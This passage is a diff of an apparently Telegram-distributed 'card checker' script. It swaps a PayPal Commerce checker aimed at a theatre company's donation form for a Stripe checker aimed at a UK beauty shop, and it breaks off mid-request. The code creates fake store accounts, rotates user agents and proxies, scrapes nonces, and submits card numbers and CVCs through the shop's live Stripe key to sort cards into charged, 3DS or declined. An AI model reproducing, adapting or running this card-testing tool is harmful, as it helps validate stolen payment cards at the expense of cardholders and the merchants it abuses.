@@ -1,439 +1,552 @@
 """
 ╔══════════════════════════════════════════════════════════════════════╗
-║  PAYPAL COMMERCE CHECKER — 𝙊𝘽𝙀𝙄𝘿𝘼 ☠                                  ║
+║  BKEE CHECKER — Stripe Auth (cucciobeauty.co.uk)                    ║
 ║  المطور: @VT_TS  |  القناة: @Obeidachkbot                            ║
 ║  © جميع الحقوق محفوظة                                                ║
 ╚══════════════════════════════════════════════════════════════════════╝
-
-فحص بطاقات عبر متجر Atlantic City Theatre Company (GiveWP + PayPal Commerce).
 """
 
-import requests
 import re
-import base64
-import random
-import string
 import time
+import uuid
 import sys
 import os
-from typing import Optional, Tuple, Dict
+import secrets
+import random
+from datetime import datetime
+from typing import Any, Dict, List, Optional, Tuple
+from urllib.parse import quote, unquote, urlencode
 
 try:
-    import urllib3
-    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-    import cloudscraper
-    import user_agent
-    from requests_toolbelt.multipart.encoder import MultipartEncoder
-    from colorama import Fore, Back, Style, init
-    init(autoreset=True)
+    import requests
+    from user_agent import generate_user_agent
 except ImportError:
     import subprocess
-    subprocess.check_call([sys.executable, "-m", "pip", "install",
-                           "urllib3", "cloudscraper", "user-agent",
-                           "requests-toolbelt", "colorama"])
-    print("Restart the script.")
-    sys.exit(0)
+    subprocess.check_call([sys.executable, "-m", "pip", "install", "requests", "user-agent"])
+    import requests
+    from user_agent import generate_user_agent
 
-# ─────────────────── إعدادات ───────────────────
-SITE = "https://atlanticcitytheatrecompany.com"
-DONATE_URL = f"{SITE}/donations/donate/"
-ADMIN_AJAX = f"{SITE}/wp-admin/admin-ajax.php"
-PAYPAL_API = "https://cors.api.paypal.com/v2/checkout/orders"
+# ─────────────────── إعدادات البوابة ───────────────────
+LINK = "https://cucciobeauty.co.uk"
+GATEWAY_NAME = "Stripe Auth"
 
-PAYPAL_CREDIT  = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ PayPal Commerce Checker"
-PAYPAL_CHANNEL = "@Obeidachkbot"
-PAYPAL_DEV     = "@VT_TS"
+# ─────────────────── الألوان ───────────────────
+class C:
+    RESET  = "\033[0m"
+    BOLD   = "\033[1m"
+    DIM    = "\033[2m"
+    RED    = "\033[91m"
+    GREEN  = "\033[92m"
+    YELLOW = "\033[93m"
+    BLUE   = "\033[94m"
+    MAGENTA= "\033[95m"
+    CYAN   = "\033[96m"
+    WHITE  = "\033[97m"
+    GRAY   = "\033[90m"
 
-# للتوافق مع bot.py
-BKEE_CREDIT  = PAYPAL_CREDIT
-BKEE_CHANNEL = PAYPAL_CHANNEL
-BKEE_DEV     = PAYPAL_DEV
+# ─────────────────── الشعار ───────────────────
+LOGO = f"""
+{C.CYAN}{C.BOLD}
+   ▄▄▄       ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄   ▄▄▄▄▄▄▄▄
+  ▐███▌     ▐████████▌ ▐████████▌ ▐████████▌ ▐████████▌
+  ██████▄   ████▌  ████▌████▌  ████▌████▌  ████▌████▌  ████▌
+ ████████▄  ████████▌ ████████▌ ████████▌ ████████▌
+ ████▌ ████▌████▌  ████▌████▌  ████▌████▌  ████▌████▌  ████▌
+ ████▌  ████▌████████▌ ▐████████▌ ▐████████▌ ▐████████▌
+  ▀▀     ▀▀  ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀   ▀▀▀▀▀▀▀▀
+{C.RESET}
+{C.MAGENTA}{C.BOLD}        ☠  𝑨𝑩𝑩𝑨𝑺 ☠  CARD CHECKER  ☠{C.RESET}
+{C.YELLOW}   ─────────────────────────────────────────────────────{C.RESET}
+{C.GREEN}   📢 قناة التيليجرام : {C.BOLD}@Obeidachkbot{C.RESET}
+{C.GREEN}   👤 المطور          : {C.BOLD}@VT_TS{C.RESET}
+{C.YELLOW}   ─────────────────────────────────────────────────────{C.RESET}
+{C.GRAY}   ⚡ السرعة     ⚡ الدقة     ⚡ الاحترافية{C.RESET}
+"""
 
+# ─────────────────── رسائل الرفض ───────────────────
+DECLINE_MESSAGES = (
+    'Your card was declined.',
+    'Your card could not be set up for future usage.',
+    'Your card number is incorrect.',
+    'Your card has expired.',
+    'Your CVC number is incorrect.',
+    'Your card does not support this type of purchase.',
+    'Your card was declined. Your request was in live mode, but used a known test card.',
+)
 
-# ─────────────────── قوائم البيانات ───────────────────
-FIRST_NAMES = ["James", "John", "Robert", "Michael", "William", "David",
-               "Richard", "Joseph", "Thomas", "Charles"]
-LAST_NAMES = ["Smith", "Johnson", "Williams", "Brown", "Jones", "Garcia",
-              "Miller", "Davis", "Rodriguez", "Martinez"]
-CITIES = ["New York", "Los Angeles", "Chicago", "Houston", "Phoenix",
-          "Philadelphia", "San Antonio", "San Diego", "Dallas", "San Jose"]
-STATES = ["AL", "AK", "AZ", "AR", "CA", "CO", "CT", "DE", "FL", "GA",
-          "HI", "ID", "IL", "IN", "IA", "KS", "KY", "LA", "ME", "MD",
-          "MA", "MI", "MN", "MS", "MO", "MT", "NE", "NV", "NH", "NJ",
-          "NM", "NY", "NC", "ND", "OH", "OK", "OR", "PA", "RI", "SC",
-          "SD", "TN", "TX", "UT", "VT", "VA", "WA", "WV", "WI", "WY"]
-STREET_NAMES = ["Main", "Oak", "Pine", "Maple", "Cedar", "Elm",
-                "Washington", "Lake", "Hill", "Park"]
+# ─────────────────── ثوابت البوت ───────────────────
+STRIPE_CREDIT  = "𝙊𝘽𝙀𝙄𝘿𝘼 ☠ Stripe Checker"
+STRIPE_CHANNEL = "@Obeidachkbot"
+STRIPE_DEV     = "@VT_TS"
 
-# ─────────────────── خريطة النتائج ───────────────────
-DECLINE_CODES = {
-    "DO_NOT_HONOR": "DECLINED",
-    "ACCOUNT_CLOSED": "DECLINED",
-    "PAYER_ACCOUNT_LOCKED_OR_CLOSED": "DECLINED",
-    "LOST_OR_STOLEN": "DECLINED",
-    "SUSPECTED_FRAUD": "DECLINED",
-    "INVALID_ACCOUNT": "DECLINED",
-    "REATTEMPT_NOT_PERMITTED": "DECLINED",
-    "ACCOUNT_BLOCKED_BY_ISSUER": "DECLINED",
-    "ORDER_NOT_APPROVED": "DECLINED",
-    "PICKUP_CARD_SPECIAL_CONDITIONS": "DECLINED",
-    "PAYER_CANNOT_PAY": "DECLINED",
-    "GENERIC_DECLINE": "DECLINED",
-    "COMPLIANCE_VIOLATION": "DECLINED",
-    "TRANSACTION_NOT_PERMITTED": "DECLINED",
-    "PAYMENT_DENIED": "DECLINED",
-    "INVALID_TRANSACTION": "DECLINED",
-    "RESTRICTED_OR_INACTIVE_ACCOUNT": "DECLINED",
-    "SECURITY_VIOLATION": "DECLINED",
-    "DECLINED_DUE_TO_UPDATED_ACCOUNT": "DECLINED",
-    "INVALID_OR_RESTRICTED_CARD": "DECLINED",
-    "EXPIRED_CARD": "DECLINED",
-    "CRYPTOGRAPHIC_FAILURE": "DECLINED",
-    "TRANSACTION_CANNOT_BE_COMPLETED": "DECLINED",
-    "TX_ATTEMPTS_EXCEED_LIMIT": "DECLINED",
-    "CVV2_FAILURE": "CVV",
-    "INSUFFICIENT_FUNDS": "FUNDS",
-    "DECLINED_PLEASE_RETRY": "RETRY",
-}
+# ─────────────────── ثوابت البوابة (cucciobeauty) ───────────────────
+STRIPE_PK = (
+    "pk_live_51JEunOFB9sxchd5wgpRZnP6VAcniiIT3GWrIFzvKSFRDhg8i8Y02LWk7"
+    "DpmumzYLOfX5sv7yQJllm3Ir7pqSCBNq00eOAzeWWn"
+)
+STRIPE_VERSION = "2025-09-30.clover"
 
+BROWSER_UAS = [
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.5 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
+]
 
-def _gen_random_data():
-    first_name = random.choice(FIRST_NAMES)
-    last_name = random.choice(LAST_NAMES)
-    email = f"{first_name.lower()}{last_name.lower()}{random.randint(100, 999)}@gmail.com"
-    phone = f"{random.randint(200, 999)}{random.randint(200, 999)}{random.randint(1000, 9999)}"
-    street_number = random.randint(100, 9999)
-    street_name = random.choice(STREET_NAMES)
-    street_type = random.choice(["St", "Ave", "Blvd", "Rd", "Ln"])
-    street_address1 = f"{street_number} {street_name} {street_type}"
-    street_address2 = f"{random.choice(['Apt', 'Unit', 'Suite'])} {random.randint(1, 999)}"
-    city = random.choice(CITIES)
-    state_abbr = random.choice(STATES)
-    zip_code = f"{random.randint(10000, 99999)}"
-    return {
-        "first_name": first_name, "last_name": last_name, "email": email,
-        "phone": phone, "street_address1": street_address1,
-        "street_address2": street_address2, "city": city,
-        "state_abbr": state_abbr, "zip_code": zip_code,
-    }
+EMAIL_DOMAINS = [
+    'gmail.com', 'yahoo.com', 'outlook.com', 'proton.me', 'icloud.com',
+    'hotmail.com', 'mailgun.co', 'momoi.re', 'protonmail.com', 'yandex.com',
+]
 
 
-def _build_headers(user_agent_str: str, content_type: Optional[str] = None) -> Dict[str, str]:
-    h = {
-        'authority': 'atlanticcitytheatrecompany.com',
-        'accept': '*/*',
-        'accept-language': 'en-US,en;q=0.9,ar;q=0.8',
-        'cache-control': 'no-cache',
-        'origin': SITE,
-        'pragma': 'no-cache',
-        'referer': DONATE_URL,
-        'sec-ch-ua': '"Chromium";v="139", "Not;A=Brand";v="99"',
-        'sec-ch-ua-mobile': '?1',
-        'sec-ch-ua-platform': '"Android"',
-        'sec-fetch-dest': 'empty',
-        'sec-fetch-mode': 'cors',
-        'sec-fetch-site': 'same-origin',
-        'user-agent': user_agent_str,
-    }
-    if content_type:
-        h['content-type'] = content_type
-    return h
+# ─────────────────── دوال مساعدة ───────────────────
+def find(pattern: str, text: str) -> Optional[str]:
+    m = re.search(pattern, text)
+    return m.group(1) if m else None
 
 
-def check_card(card: str, amount: str = "5.00", proxy: Optional[str] = None) -> str:
-    """
-    فحص بطاقة عبر PayPal Commerce (GiveWP).
-    - card: card|mm|yy|cvv
-    - amount: مبلغ التبرع (افتراضي 5.00)
-    - proxy: بروكسي اختياري
-    Returns: نص النتيجة (مثل 'Thank You For Your Donation' أو 'DO_NOT_HONOR' ...)
-    """
+def gstr(source: str, start: str, end: str) -> Optional[str]:
     try:
-        parts = card.strip().split("|")
-        if len(parts) < 4:
-            return "Invalid card format ⚠️"
-        n, mm, yy, cvc = parts[0], parts[1], parts[2], parts[3]
-        if "20" in yy:
-            yy = yy.split("20")[1]
-        if len(mm) == 1:
-            mm = "0" + mm
-
-        d = _gen_random_data()
-        first_name = d["first_name"]
-        last_name = d["last_name"]
-        email = d["email"]
-        street_address1 = d["street_address1"]
-        street_address2 = d["street_address2"]
-        city = d["city"]
-        state_abbr = d["state_abbr"]
-        zip_code = d["zip_code"]
-
-        user = user_agent.generate_user_agent()
-        r = requests.session()
-        r.verify = False
-        if proxy:
-            r.proxies = {"http": proxy, "https": proxy}
-
-        # 1) GET donate page
-        headers = {
-            'authority': 'atlanticcitytheatrecompany.com',
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
-            'accept-language': 'en-US,en;q=0.9,ar;q=0.8',
-            'cache-control': 'no-cache',
-            'pragma': 'no-cache',
-            'sec-ch-ua': '"Chromium";v="139", "Not;A=Brand";v="99"',
-            'sec-ch-ua-mobile': '?1',
-            'sec-ch-ua-platform': '"Android"',
-            'sec-fetch-dest': 'document',
-            'sec-fetch-mode': 'navigate',
-            'sec-fetch-site': 'cross-site',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
-            'user-agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-        }
-        try:
-            response = r.get(DONATE_URL, headers=headers, timeout=30)
-        except requests.exceptions.ProxyError:
-            return "Proxy error ⚠️"
-        except requests.exceptions.Timeout:
-            return "Timeout ⚠️"
-        except Exception as e:
-            return f"Connection error ⚠️ ({type(e).__name__})"
-
-        try:
-            ssa = re.search(r'name="give-form-hash" value="(.*?)"', response.text).group(1)
-            ssa00 = re.search(r'name="give-form-id-prefix" value="(.*?)"', response.text).group(1)
-            ss000a00 = re.search(r'name="give-form-id" value="(.*?)"', response.text).group(1)
-            enc = re.search(r'"data-client-token":"(.*?)"', response.text).group(1)
-            decoded_bytes = base64.b64decode(enc)
-            dec = decoded_bytes.decode('utf-8')
-            au = re.search(r'"accessToken":"(.*?)"', dec).group(1)
-        except Exception as e:
-            return f"Page parse error ⚠️ ({type(e).__name__})"
-
-        # 2) First AJAX
-        data = {
-            'give-honeypot': '',
-            'give-form-id-prefix': ssa00,
-            'give-form-id': ss000a00,
-            'give-form-title': '',
-            'give-current-url': DONATE_URL,
-            'give-form-url': DONATE_URL,
-            'give-form-minimum': amount,
-            'give-form-maximum': '999999.99',
-            'give-form-hash': ssa,
-            'give-price-id': 'custom',
-            'give-amount': amount,
-            'give_stripe_payment_method': '',
-            'payment-mode': 'paypal-commerce',
-            'give_first': first_name,
-            'give_last': last_name,
-            'give_email': email,
-            'give_comment': '',
-            'card_name': f"{first_name} {last_name}",
-            'card_exp_month': '',
-            'card_exp_year': '',
-            'billing_country': 'US',
-            'card_address': street_address1,
-            'card_address_2': street_address2,
-            'card_city': city,
-            'card_state': state_abbr,
-            'card_zip': zip_code,
-            'give_action': 'purchase',
-            'give-gateway': 'paypal-commerce',
-            'action': 'give_process_donation',
-            'give_ajax': 'true',
-        }
-        headers_ajax = _build_headers(
-            'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-            'application/x-www-form-urlencoded; charset=UTF-8'
-        )
-        headers_ajax['x-requested-with'] = 'XMLHttpRequest'
-        try:
-            r.post(ADMIN_AJAX, headers=headers_ajax, data=data, timeout=30)
-        except Exception as e:
-            return f"AJAX1 error ⚠️ ({type(e).__name__})"
-
-        # 3) Second AJAX — create order
-        multipart_data = MultipartEncoder({
-            'give-honeypot': (None, ''),
-            'give-form-id-prefix': (None, ssa00),
-            'give-form-id': (None, ss000a00),
-            'give-form-title': (None, ''),
-            'give-current-url': (None, DONATE_URL),
-            'give-form-url': (None, DONATE_URL),
-            'give-form-minimum': (None, amount),
-            'give-form-maximum': (None, '999999.99'),
-            'give-form-hash': (None, ssa),
-            'give-price-id': (None, 'custom'),
-            'give-amount': (None, amount),
-            'give_stripe_payment_method': (None, ''),
-            'payment-mode': (None, 'paypal-commerce'),
-            'give_first': (None, first_name),
-            'give_last': (None, last_name),
-            'give_email': (None, email),
-            'give_comment': (None, ''),
-            'card_name': (None, f"{first_name} {last_name}"),
-            'card_exp_month': (None, ''),
-            'card_exp_year': (None, ''),
-            'billing_country': (None, 'US'),
-            'card_address': (None, street_address1),
-            'card_address_2': (None, street_address2),
-            'card_city': (None, city),
-            'card_state': (None, state_abbr),
-            'card_zip': (None, zip_code),
-            'give-gateway': (None, 'paypal-commerce'),
-        })
-        headers_mp = _build_headers(
-            'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-            multipart_data.content_type
-        )
-        try:
-            response = r.post(
-                ADMIN_AJAX,
-                params={'action': 'give_paypal_commerce_create_order'},
-                headers=headers_mp,
-                data=multipart_data,
-                timeout=30,
-            )
-            mero = response.json()['data']['id']
-        except Exception as e:
-            return f"Create order error ⚠️ ({type(e).__name__})"
-
-        # 4) PayPal confirm-payment-source
-        headers_paypal = {
-            'authority': 'cors.api.paypal.com',
-            'accept': '*/*',
-            'accept-language': 'en-US,en;q=0.9,ar;q=0.8',
-            'authorization': f'Bearer {au}',
-            'braintree-sdk-version': '3.32.0-payments-sdk-dev',
-            'cache-control': 'no-cache',
-            'content-type': 'application/json',
-            'origin': 'https://assets.braintreegateway.com',
-            'paypal-client-metadata-id': 'c183be26c76a1a27ecec4d4845656885',
-            'pragma': 'no-cache',
-            'referer': 'https://assets.braintreegateway.com/',
-            'sec-ch-ua': '"Chromium";v="139", "Not;A=Brand";v="99"',
-            'sec-ch-ua-mobile': '?1',
-            'sec-ch-ua-platform': '"Android"',
-            'sec-fetch-dest': 'empty',
-            'sec-fetch-mode': 'cors',
-            'sec-fetch-site': 'cross-site',
-            'user-agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-        }
-        json_data = {
-            'payment_source': {
-                'card': {
-                    'number': n,
-                    'expiry': f'20{yy}-{mm}',
-                    'security_code': cvc,
-                    'attributes': {
-                        'verification': {'method': 'SCA_WHEN_REQUIRED'},
-                    },
-                },
-            },
-            'application_context': {'vault': False},
-        }
-        try:
-            r.post(
-                f'{PAYPAL_API}/{mero}/confirm-payment-source',
-                headers=headers_paypal,
-                json=json_data,
-                timeout=30,
-            )
-        except Exception as e:
-            return f"PayPal confirm error ⚠️ ({type(e).__name__})"
-
-        # 5) Third AJAX — approve order
-        multipart_data2 = MultipartEncoder({
-            'give-honeypot': (None, ''),
-            'give-form-id-prefix': (None, ssa00),
-            'give-form-id': (None, ss000a00),
-            'give-form-title': (None, ''),
-            'give-current-url': (None, DONATE_URL),
-            'give-form-url': (None, DONATE_URL),
-            'give-form-minimum': (None, amount),
-            'give-form-maximum': (None, '999999.99'),
-            'give-form-hash': (None, ssa),
-            'give-price-id': (None, 'custom'),
-            'give-amount': (None, amount),
-            'give_stripe_payment_method': (None, ''),
-            'payment-mode': (None, 'paypal-commerce'),
-            'give_first': (None, first_name),
-            'give_last': (None, last_name),
-            'give_email': (None, email),
-            'give_comment': (None, ''),
-            'card_name': (None, f"{first_name} {last_name}"),
-            'card_exp_month': (None, ''),
-            'card_exp_year': (None, ''),
-            'billing_country': (None, 'US'),
-            'card_address': (None, street_address1),
-            'card_address_2': (None, street_address2),
-            'card_city': (None, city),
-            'card_state': (None, state_abbr),
-            'card_zip': (None, zip_code),
-            'give-gateway': (None, 'paypal-commerce'),
-        })
-        headers_mp2 = _build_headers(
-            'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
-            multipart_data2.content_type
-        )
-        try:
-            response = r.post(
-                ADMIN_AJAX,
-                params={'action': 'give_paypal_commerce_approve_order', 'order': mero},
-                headers=headers_mp2,
-                data=multipart_data2,
-                timeout=30,
-            )
-        except Exception as e:
-            return f"Approve order error ⚠️ ({type(e).__name__})"
-
-        text = response.text
-
-        # 6) Parse result
-        if 'true' in text:
-            return "Thank You For Your Donation"
-        for code, label in DECLINE_CODES.items():
-            if code in text:
-                return code
-        try:
-            result = response.json()['data']['error']
-            return result
-        except Exception:
-            return "UNKNOWN_ERROR"
-
-    except Exception as e:
-        return f"ERROR: {type(e).__name__}"
+        return source.split(start, 1)[1].split(end, 1)[0]
+    except IndexError:
+        return ""
 
 
-def classify(result: str) -> Tuple[str, str]:
-    """تصنيف النتيجة → (status, icon)."""
+def classify(result: str):
+    """تصنيف النتيجة — يعيد (status, color, icon)."""
     low = (result or "").lower()
-    if "thank you for your donation" in low:
+    if result in ("Approved", "succeeded"):
+        return "CHARGED", C.GREEN, "✅"
+    if "3ds" in low or "requires_action" in low or "authentication" in low:
+        return "3DS", C.YELLOW, "🔐"
+    if ("declined" in low or "incorrect" in low or "expired" in low
+            or "could not" in low or "failed" in low):
+        return "DECLINED", C.RED, "❌"
+    if ("no option" in low or "not found" in low or "empty" in low
+            or "timeout" in low or "error" in low):
+        return "ERROR", C.YELLOW, "⚠️"
+    return "UNKNOWN", C.MAGENTA, "❓"
+
+
+def classify_simple(result: str):
+    """تصنيف بدون ألوان (للبوت)."""
+    low = (result or "").lower()
+    if result in ("Approved", "succeeded"):
         return "CHARGED", "✅"
-    if "cvv2_failure" in low:
-        return "CVV", "🔐"
-    if "insufficient_funds" in low:
-        return "FUNDS", "💸"
-    if "declined_please_retry" in low:
-        return "RETRY", "🔄"
-    for code in DECLINE_CODES:
-        if code.lower() in low:
-            return "DECLINED", "❌"
-    if "proxy" in low or "timeout" in low or "connection" in low or "error" in low:
+    if "3ds" in low or "requires_action" in low or "authentication" in low:
+        return "3DS", "🔐"
+    if ("declined" in low or "incorrect" in low or "expired" in low
+            or "could not" in low or "failed" in low):
+        return "DECLINED", "❌"
+    if ("no option" in low or "not found" in low or "empty" in low
+            or "timeout" in low or "error" in low):
         return "ERROR", "⚠️"
     return "UNKNOWN", "❓"
 
 
-# ─────────────────── CLI للاختبار ───────────────────
-if __name__ == "__main__":
-    print(f"\n{'=' * 60}\n  {PAYPAL_CREDIT}\n{'=' * 60}")
-    card = input("💳 Card (cc|mm|yy|cvv): ").strip()
-    am = input("💰 Amount (default 5.00): ").strip() or "5.00"
-    print("⏳ Checking...")
+def _fmt_proxy(p: str) -> str:
+    """تحويل صيغة البروكسي إلى URL."""
+    if not p:
+        return ""
+    p = p.strip()
+    if p.startswith(("http://", "https://", "socks4://", "socks5://", "socks5h://")):
+        return p
+    parts = p.split(":")
+    if len(parts) == 2:
+        return f"http://{p}"
+    if len(parts) == 4:
+        return f"http://{parts[2]}:{parts[3]}@{parts[0]}:{parts[1]}"
+    return f"http://{p}"
+
+
+def _parse_card(ccx: str) -> Optional[Tuple[str, str, str, str]]:
+    """تحليل البطاقة — يعيد (number, month, year, cvc) أو None."""
+    parts = [part.strip() for part in ccx.strip().split('|')]
+    if len(parts) != 4:
+        return None
+    number, month, year, cvc = parts
+    if not number.isdigit() or not 12 <= len(number) <= 19:
+        return None
+    if not month.isdigit() or not 1 <= int(month) <= 12:
+        return None
+    month = month.zfill(2)
+    if not year.isdigit():
+        return None
+    if len(year) == 4:
+        year = year[2:]
+    elif len(year) == 1:
+        return None
+    if not cvc.isdigit() or not 3 <= len(cvc) <= 4:
+        return None
+    return number, month, year, cvc
+
+
+def _headers_default(ua: str) -> Dict[str, str]:
+    return {
+        'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8',
+        'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+        'cache-control': 'no-cache',
+        'dnt': '1',
+        'pragma': 'no-cache',
+        'priority': 'u=0, i',
+        'sec-ch-ua': '"Not:A-Brand";v="8", "Chromium";v="156", "Brave";v="156"',
+        'sec-ch-ua-mobile': '?0',
+        'sec-ch-ua-platform': '"Windows"',
+        'sec-fetch-dest': 'document',
+        'sec-fetch-mode': 'navigate',
+        'sec-fetch-site': 'none',
+        'sec-fetch-user': '?1',
+        'upgrade-insecure-requests': '1',
+        'user-agent': ua,
+    }
+
+
+# ─────────────────── الدالة الرئيسية للفحص ───────────────────
+def Paymnt(ccx: str, proxy: Optional[str] = None, timeout: int = 30) -> str:
+    """
+    فحص بطاقة عبر Stripe Auth — بوابة cucciobeauty.co.uk.
+    يعيد: 'succeeded' | 'requires_action' | 'declined' | رسالة خطأ
+    """
+    parsed = _parse_card(ccx)
+    if not parsed:
+        return 'Invalid card format ⚠️'
+    cc, mm, yy, cvv = parsed
+
+    email = (
+        f"{secrets.token_hex(3)}{int(time.time()*1000)%100000}"
+        f"@{random.choice(EMAIL_DOMAINS)}"
+    )
+    timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    ua = random.choice(BROWSER_UAS)
+
+    ss = requests.Session()
+    if proxy:
+        px = _fmt_proxy(proxy)
+        ss.proxies.update({"http": px, "https": px})
+
+    # 1) جلب صفحة my-account
+    try:
+        r = ss.get(f'{LINK}/my-account/', headers=_headers_default(ua), timeout=timeout)
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.ConnectTimeout:
+        return 'Connection timeout ⚠️'
+    except requests.exceptions.ReadTimeout:
+        return 'Read timeout ⚠️'
+    except requests.exceptions.ConnectionError as e:
+        return f'Connection error ⚠️ ({type(e).__name__})'
+    except Exception as e:
+        return f'Connection error ⚠️ ({type(e).__name__})'
+
+    regnonce = gstr(r.text, 'name="woocommerce-register-nonce" value="', '"')
+    if not regnonce:
+        return 'Page not found ⚠️'
+
+    # 2) تسجيل حساب جديد (نفس بيانات كودك)
+    try:
+        ss.post(
+            f'{LINK}/my-account/',
+            headers={
+                **_headers_default(ua),
+                'content-type': 'application/x-www-form-urlencoded',
+                'origin': LINK,
+                'referer': f'{LINK}/my-account/',
+            },
+            data={
+                'email': email,
+                'mailchimp_woocommerce_newsletter': '1',
+                'wc_order_attribution_source_type': 'organic',
+                'wc_order_attribution_referrer': 'https://www.google.com/',
+                'wc_order_attribution_utm_campaign': '(none)',
+                'wc_order_attribution_utm_source': 'google',
+                'wc_order_attribution_utm_medium': 'organic',
+                'wc_order_attribution_utm_content': '(none)',
+                'wc_order_attribution_utm_id': '(none)',
+                'wc_order_attribution_utm_term': '(none)',
+                'wc_order_attribution_utm_source_platform': '(none)',
+                'wc_order_attribution_utm_creative_format': '(none)',
+                'wc_order_attribution_utm_marketing_tactic': '(none)',
+                'wc_order_attribution_session_entry': f'{LINK}/privacy-policy/',
+                'wc_order_attribution_session_start_time': timestamp,
+                'wc_order_attribution_session_pages': '1',
+                'wc_order_attribution_session_count': '2',
+                'wc_order_attribution_user_agent': ua,
+                'woocommerce-register-nonce': regnonce,
+                '_wp_http_referer': '/my-account/',
+                'register': 'Register',
+            },
+            timeout=timeout,
+        )
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Registration error ⚠️ ({type(e).__name__})'
+    except Exception as e:
+        return f'Registration error ⚠️ ({type(e).__name__})'
+
+    # 3) جلب صفحة payment-methods
+    try:
+        r = ss.get(
+            f'{LINK}/my-account/payment-methods/',
+            headers={**_headers_default(ua), 'referer': f'{LINK}/my-account/'},
+            timeout=timeout,
+        )
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Payment methods error ⚠️ ({type(e).__name__})'
+
+    # 4) جلب صفحة add-payment-method
+    try:
+        r = ss.get(
+            f'{LINK}/my-account/add-payment-method/',
+            headers={**_headers_default(ua),
+                     'referer': f'{LINK}/my-account/payment-methods/'},
+            timeout=timeout,
+        )
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Payment page error ⚠️ ({type(e).__name__})'
+
+    create_payment_intent = gstr(r.text, 'createAndConfirmSetupIntentNonce":"', '"')
+    if not create_payment_intent:
+        return 'The add key was not found ⚠️'
+
+    # 5) Stripe payment_methods
+    try:
+        data = (
+            f'type=card&card[number]={cc}&card[cvc]={cvv}'
+            f'&card[exp_year]={yy}&card[exp_month]={mm}'
+            f'&allow_redisplay=unspecified'
+            f'&billing_details[address][country]=GB'
+            f'&pasted_fields=number%2Ccvc'
+            f'&payment_user_agent=stripe.js%2F39f8e4a117%3B+stripe-js-v3%2F39f8e4a117%3B+payment-element%3B+deferred-intent'
+            f'&referrer=https%3A%2F%2Fcucciobeauty.co.uk'
+            f'&time_on_page=15200'
+            f'&client_attribution_metadata[client_session_id]={uuid.uuid4()}'
+            f'&client_attribution_metadata[merchant_integration_source]=elements'
+            f'&client_attribution_metadata[merchant_integration_subtype]=payment-element'
+            f'&client_attribution_metadata[merchant_integration_version]=2021'
+            f'&client_attribution_metadata[payment_intent_creation_flow]=deferred'
+            f'&client_attribution_metadata[payment_method_selection_flow]=merchant_specified'
+            f'&client_attribution_metadata[elements_session_id]=elements_session_{secrets.token_hex(6)}'
+            f'&client_attribution_metadata[elements_session_config_id]={uuid.uuid4()}'
+            f'&client_attribution_metadata[merchant_integration_additional_elements][0]=payment'
+            f'&guid={uuid.uuid4()}'
+            f'&muid={uuid.uuid4()}'
+            f'&sid={uuid.uuid4()}'
+            f'&key={STRIPE_PK}'
+            f'&_stripe_version={STRIPE_VERSION}'
+        )
+        resp = ss.post(
+            'https://api.stripe.com/v1/payment_methods',
+            headers={
+                'accept': 'application/json',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'content-type': 'application/x-www-form-urlencoded',
+                'origin': 'https://js.stripe.com',
+                'referer': 'https://js.stripe.com/',
+                'user-agent': ua,
+            },
+            data=data,
+            timeout=timeout,
+        )
+    except requests.exceptions.ProxyError:
+        return 'Proxy error ⚠️'
+    except requests.exceptions.RequestException as e:
+        return f'Stripe API error ⚠️ ({type(e).__name__})'
+
+    idpm = gstr(resp.text, '"id": "', '"')
+    if not idpm:
+        message = gstr(resp.text, '"message": "', '"')
+        return message or 'There is no option to add card ⚠️'
+
+    # 6) تأكيد SetupIntent
+    try:
+        resp = ss.post(
+            f'{LINK}/wp-admin/admin-ajax.php',
+            headers={
+                'accept': '*/*',
+                'accept-language': 'en-US,en;q=0.9,id;q=0.8',
+                'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
+                'dnt': '1',
+                'origin': LINK,
+                'pragma': 'no-cache',
+                'priority': 'u=1, i',
+                'referer': f'{LINK}/my-account/add-payment-method/',
